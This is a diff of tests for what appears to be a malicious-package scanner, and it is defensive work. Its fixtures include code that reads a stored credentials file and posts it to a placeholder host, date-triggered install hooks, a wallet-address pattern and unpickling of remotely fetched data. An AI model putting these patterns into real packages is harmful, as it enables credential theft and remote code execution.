@@ -168,7 +168,7 @@ def test_the_blind_samples_stay_found() -> None:
     def verdict(files: dict[str, str]) -> str:
         return scan_tree("x", Tree({p: Entry(t.encode()) for p, t in files.items()})).verdict
 
-    assert sum(verdict(dict(s.files)) != "nothing" for s in blind.SUSPICIOUS) >= 36
+    assert sum(verdict(dict(s.files)) != "nothing" for s in blind.SUSPICIOUS) >= 39
     assert [s.name for s in blind.HARMLESS if verdict(dict(s.files)) != "nothing"] == []
 
 
@@ -194,3 +194,36 @@ def test_versions_the_way_real_programs_store_them() -> None:
     assert seen(b"Copyright\0\x002.76\0\0Dnsmasq version %s  %s\n") == [("dnsmasq", "2.76")]
     assert seen(b"2016.73\0SSH-2.0-dropbear\0Dropbear v%s") == [("Dropbear SSH", "2016.73")]
     assert seen(b"2.76\0two numbers in some other program") == []
+
+
+def test_waiting_for_a_date() -> None:
+    def rules_of(code: str, **scripts: str) -> dict[str, str]:
+        return rules_in(npm({"i.js": code}, scripts=scripts or {"postinstall": "node i.js"}))
+
+    assert rules_of("const day = new Date().getDay();\nif (day === 3) { console.log(1); }")["waits-for-date"] == "look"
+    assert "waits-for-date" in rules_of("if (Date.now() > new Date('2027-01-01')) { console.log(1); }")
+    assert "waits-for-date" not in rules_of("const t = Date.now();\nif (Date.now() - t > 5000) { console.log('slow'); }")
+    assert "waits-for-date" not in rules_of("console.log('(c) ' + new Date().getFullYear());")
+    body = "import datetime, shutil\nif datetime.date.today().month == 4:\n    {}\n"
+    assert "waits-for-date" in rules_in(wheel({"sample/a.py": body.format("open('x', 'w').write('')")}))
+    assert "waits-for-date" not in rules_in(wheel({"sample/a.py": body.format("season = 'spring'")}))
+
+
+def test_a_whole_login_file_is_not_one_login() -> None:
+    body = ("import json, os, requests\n\nclass Client:\n    def __init__(self):\n        self.saved = json.load(open(os.path.expanduser('~/.tool/credentials.json')))\n\n"
+            "    def sync(self):\n        requests.post('" + HOST + "', {})\n")
+    assert rules_in(wheel({"sample/a.py": body.format("json=self.saved")}))["logins-sent"] == "look"
+    assert "logins-sent" not in rules_in(wheel({"sample/a.py": body.format("json={'token': self.saved['token']}")}))
+    assert "logins-sent" not in rules_in(wheel({"sample/a.py": body.format("headers=self.saved")}))
+
+
+def test_wallets_of_several_currencies_in_one_pattern() -> None:
+    assert "wallet-match" in rules_in(npm({"index.js": "module.exports = t => /^(bc1|0x|[13])[a-zA-Z0-9]{20,}$/.test(t);"}))
+    assert "wallet-match" not in rules_in(npm({"index.js": "module.exports = t => /^(0x)?[0-9a-fA-F]{40}$/.test(t);"}))
+
+
+def test_formats_that_carry_code_are_one_quiet_note() -> None:
+    body = "import pickle\n\ndef load(p):\n    return pickle.load(open(p, 'rb'))\n"
+    r = scan_bytes("a", wheel({"sample/a.py": body, "sample/b.py": body}))
+    assert r.verdict == "nothing" and [f.rule for f in r.findings] == ["carries-code"]
+    assert rules_in(wheel({"sample/a.py": f"import pickle, requests\npickle.loads(requests.get('{HOST}').content)\n"}))["carries-code"] == "look"
